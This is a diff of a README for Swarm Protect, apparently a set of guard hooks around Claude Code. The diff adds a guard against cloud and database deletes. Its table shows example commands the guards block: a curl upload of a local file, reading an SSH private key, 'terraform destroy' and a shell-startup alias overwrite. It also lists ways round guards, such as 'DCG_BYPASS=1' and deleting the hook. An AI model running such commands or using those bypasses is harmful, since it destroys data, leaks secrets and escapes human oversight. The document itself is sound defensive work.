@@ -8,7 +8,7 @@ Protection for unsupervised AI agents. Works with Claude Code today.
 
 An AI agent on your machine can delete a folder, discard a branch or copy a private key in one line. Swarm Protect puts a wall of small guards around it. Each one watches for one kind of damage, and stops it before it happens.
 
-<img src="docs/img/wall.svg" width="100%" alt="An agent in the middle tries to delete files, send them out, open a port, rewrite its own rules and discard git work. The guard that watches each kind of action stops it. Allowed actions run. Blocked ones tell the agent a safe way to go on, and are logged on your own machine.">
+<img src="docs/img/wall.svg" width="100%" alt="An agent in the middle tries to delete files, send them out, open a port, rewrite its own rules, discard git work and wipe databases. The guard that watches each kind of action stops it. Allowed actions run. Blocked ones tell the agent a safe way to go on, and are logged on your own machine.">
 
 **Who it's for:** people who let Claude Code run on their own machine with few permission prompts, or unattended. If every session already runs in a container you can throw away, you need this less.
 
@@ -72,7 +72,7 @@ The guards are attacked every night by a program that invents new disguises for 
 
 <img src="docs/img/nightly.svg" width="100%" alt="A nightly loop writes new attacks, proves each one does real damage in a sealed container, runs them at the guards, and fixes what got past. Over five scored nights 15 of 705 got past these guards, and 312 of 705 got past a plain list of banned commands.">
 
-The guards pass their own 2,352 test cases, which proves little. These results count for more, and each says who wrote the test:
+The guards pass their own 2,924 test cases, which proves little. These results count for more, and each says who wrote the test:
 
 | Test, and who wrote it | These guards | A plain list of banned command names |
 |---|---|---|
@@ -82,7 +82,7 @@ The guards pass their own 2,352 test cases, which proves little. These results c
 | Three outside benchmarks, 264 harmful commands (0.5.0) | stopped 132 | 131 of the 250 it could be scored on |
 | The same benchmarks, 147 harmless commands | blocked 4 | 47 of the 145 it could be scored on |
 
-- **Half the harmful commands in the outside benchmarks get through.** Of those 132 misses, 124 are damage the guards don't claim to cover (cloud and database commands, killing processes, other tools' own files) and 8 are known limits. That sorting is the maintainer's; [every one is listed](docs/scoreboard.md) with its reason, so you can disagree.
+- **Half the harmful commands in the outside benchmarks get through.** Of those 132 misses, 124 are damage the guards don't claim to cover (cloud and database commands, killing processes, other tools' own files) and 8 are known limits. `remote-data-guard` was added after that run and covers the cloud and database ones; the benchmarks have not been scored again. That sorting is the maintainer's; [every one is listed](docs/scoreboard.md) with its reason, so you can disagree.
 - **All 15 nightly misses are one shape,** allowed on purpose: new text written over a file in a protected folder.
 - **The nightly numbers are the maintainer's own,** and the attack program is not in this repo. Each attack is first run in a sealed container to prove it does the damage.
 
@@ -96,6 +96,7 @@ Every night's score, how the attacks are made, and the fix that looked good but 
 | `git-guard` | Git commands that destroy work: `reset --hard`, `clean -f`, `checkout .`, `restore .`, `stash drop/clear`, `push --force`, `branch -D` | `git reset --hard` |
 | `egress-guard` | Sending local data to a host you haven't allowed, with curl, wget, `nc`, `scp` or `rsync` | `curl -d @notes.txt https://example.net/in` |
 | `credential-guard` | Reading or copying private key files and cloud credential files. Using a key (`ssh -i`, `ssh-add`) stays allowed | `cat ~/.ssh/id_ed25519` |
+| `remote-data-guard` | Destroying cloud resources or wiping a database: `terraform destroy`, `aws`, `gcloud`, `az`, `kubectl` and other tools' deletes, `DROP`, `TRUNCATE`, `DELETE` with no `WHERE`, Docker volumes. A database shown to be on your own machine is left alone | `terraform destroy -auto-approve` |
 | `config-guard` | The agent changing its own rules (Claude settings, hooks, agents, skills, `CLAUDE.md`, shell start-up files, SSH config, git hooks) or writing secret files (`.env`, keys) | `echo 'alias ls=true' >> ~/.zshrc` |
 | `listen-bind-guard` | Dev servers and tunnels exposed beyond your machine | `npm run dev -- --host 0.0.0.0` |
 | `icloud-walk-guard` | macOS only: searches that walk into iCloud-synced folders and download evicted files again | `du -sh ~` |
@@ -111,13 +112,13 @@ From each project's own README and docs, and the Claude Code docs, read on 20 De
 
 | | This project | [dcg](https://github.com/Dicklesworthstone/destructive_command_guard) | [cc-safety-net](https://github.com/kenryu42/claude-code-safety-net) | Claude Code's own [sandbox](https://code.claude.com/docs/en/sandboxing) and [auto mode](https://code.claude.com/docs/en/permission-modes#what-the-classifier-blocks-by-default) |
 |---|---|---|---|---|
-| **Covers** | Deletes, git, uploads, private keys, the agent's own rules, open ports, hidden text in web pages. **No cloud or database commands** | Deletes, git and disks by default. "50+ Security Packs" you can switch on: "Databases, Kubernetes, Docker, AWS/GCP/Azure, Terraform, and more" | "Destructive commands and access to secrets such as SSH keys and `.env` files", in the shell and in file tools. Rulebooks you can add for Terraform, AWS, gcloud and Azure | Sandbox: limits where shell commands can write and which hosts they reach. Auto mode: a model reviews each action, including force pushes, `git reset --hard`, cloud deletes and `terraform destroy` |
+| **Covers** | Deletes, git, uploads, private keys, the agent's own rules, open ports, hidden text in web pages, and cloud and database deletes | Deletes, git and disks by default. "50+ Security Packs" you can switch on: "Databases, Kubernetes, Docker, AWS/GCP/Azure, Terraform, and more" | "Destructive commands and access to secrets such as SSH keys and `.env` files", in the shell and in file tools. Rulebooks you can add for Terraform, AWS, gcloud and Azure | Sandbox: limits where shell commands can write and which hosts they reach. Auto mode: a model reviews each action, including force pushes, `git reset --hard`, cloud deletes and `terraform destroy` |
 | **Works with** | Claude Code only | Claude Code, Codex, Gemini CLI, Copilot CLI, Cursor and more; also Windows | 16 coding agents, on macOS, Linux and Windows | Claude Code. Sandbox: macOS, Linux and WSL2 |
 | **Install** | Clone, then run a script | `brew install dicklesworthstone/tap/dcg`, then `dcg install` | `npx -y cc-safety-net@latest install` (Node.js 22 or later) | Built in. The sandbox "is off until you turn it on"; auto mode is the starting mode from 2.1.283 |
 | **Can the agent switch it off?** | As a plugin, yes, if it is determined to. With the [managed install](managed/) (macOS, your admin password), no session can | Its README says "a determined attacker can bypass this hook", and lists `DCG_BYPASS=1` and deleting the hook from the settings file as ways round it | Its policy file is protected from the agent; [its docs](https://ccsafetynet.com/docs/guides/known-limitations) say custom rule files are not | Sandbox: it "isn't a security boundary". Claude can rerun a command outside it, in auto mode without asking you, unless you turn on strict mode |
 | **Are its misses published?** | Yes: [every miss on three outside benchmarks](docs/scoreboard.md), and [the known limits](docs/limits.md) | Limits, in its [README](https://github.com/Dicklesworthstone/destructive_command_guard#inherent-limitations); no miss rate there | Limits, [in detail](https://ccsafetynet.com/docs/guides/known-limitations); no miss rate there | Auto mode: yes. Anthropic [reported](https://www.anthropic.com/research/claude-code-auto-mode) in March 2026 that it missed 17% of 52 real overeager actions |
 
-**Pick one of the others** if you need cloud or database rules, use an agent other than Claude Code, or want a one-line install. cc-safety-net also stops reads of `.env` files and reads made with Claude's file tools, which this project does not. **Pick this one** if you want uploads to unlisted hosts refused by default, or guards that an unattended session cannot switch off.
+**Pick one of the others** if you use an agent other than Claude Code or want a one-line install. cc-safety-net also stops reads of `.env` files and reads made with Claude's file tools, which this project does not. **Pick this one** if you want uploads to unlisted hosts refused by default, or guards that an unattended session cannot switch off.
 
 **Expect it to refuse some ordinary work.** Of 412 commands from [NL2Bash](https://github.com/TellinaTool/nl2bash), a public set of shell one-liners, that changed nothing when run in a container, it blocks 50. Try it on your own commands first: that number is the one that matters.
 
@@ -158,6 +159,7 @@ Copy `config.example.json` to `~/.config/claude-safety/config.json` and edit it.
 - the hosts data may be sent to
 - the folders iCloud syncs
 - the credential files an agent must not read (`credential_paths`; `[]` switches `credential-guard` off)
+- the cloud resources and databases an agent may destroy (`remote_delete_allowed`; `"remote_delete_guard": false` switches `remote-data-guard` off)
 
 The example allows no upload hosts. Add one only when the agent genuinely needs to send data there, because a code-hosting or package API also accepts uploads: allowing `api.github.com` lets an agent post any file to a public gist. Every key and its default is in [CONTRACT.md](CONTRACT.md).
 
@@ -183,7 +185,7 @@ An agent that can write and run code can in principle do anything your user acco
 - **A script file is judged by how it is run, not by what is inside it.** The same goes for text built by `sed` or `awk` and piped into `sh`.
 - **New text can be written over a file in a protected folder.** `echo x > ~/Documents/notes.txt` is allowed; deleting or emptying the file is refused.
 - **One named file can still be deleted.** `rm ~/notes.txt`, with no `-r` or `-f` and outside a protected folder, is ordinary work and is allowed.
-- **Cloud, database and deploy commands** (`aws`, `kubectl`, `terraform`, `psql`) are not judged.
+- **Cloud and database deletes are read from the command line only.** One made by a script, a `.sql` file or a program's own library is not seen, and neither are deploys. See [the limits](docs/limits.md#cloud-and-database-deletes).
 - **Printing a token** (`gh auth token`, `echo $GITHUB_TOKEN`) is not stopped, and `credential-guard` is not wired to Claude's Read tool.
 - **Publishing** with `git push` (other than a force-push), `npm publish` or `twine upload` is not judged.
 - **Harmless deletes outside the session folder are refused too.** `rm -rf ~/.cache/pip` is blocked until you add the folder to `delete_allowed_roots`.
@@ -201,4 +203,4 @@ Bug reports, guard bypasses and new test cases are the most useful contributions
 
 Swarm Protect is an independent project. It is not made or endorsed by Anthropic.
 
-Everything here is MIT ([LICENSE](LICENSE)) except `guards/command-guard.sh`, which is derived from the command-safety rules of [Tura](https://github.com/Tura-AI/tura) and is therefore licensed AGPL-3.0-or-later ([guards/LICENSE-AGPL-3.0.txt](guards/LICENSE-AGPL-3.0.txt)). You can use it freely; if you distribute a modified version, share your changes under the same licence.
+Everything here is MIT ([LICENSE](LICENSE)) except `guards/command-guard.sh`, which is derived from the command-safety rules of [Tura](https://github.com/Tura-AI/tura) and is therefore licensed AGPL-3.0-or-later ([guards/LICENSE-AGPL-3.0.txt](guards/LICENSE-AGPL-3.0.txt)). You can use it freely; if you distribute a modified version, share your changes under the same licence. The list of commands `remote-data-guard` covers was drawn up from [shellfirm](https://github.com/kaplanelad/shellfirm) (Apache-2.0) and [cc-safety-net's rulebooks](https://github.com/cc-safety-net/rulebooks) (MIT); their licences are in [guards/THIRD-PARTY-LICENSES.txt](guards/THIRD-PARTY-LICENSES.txt).
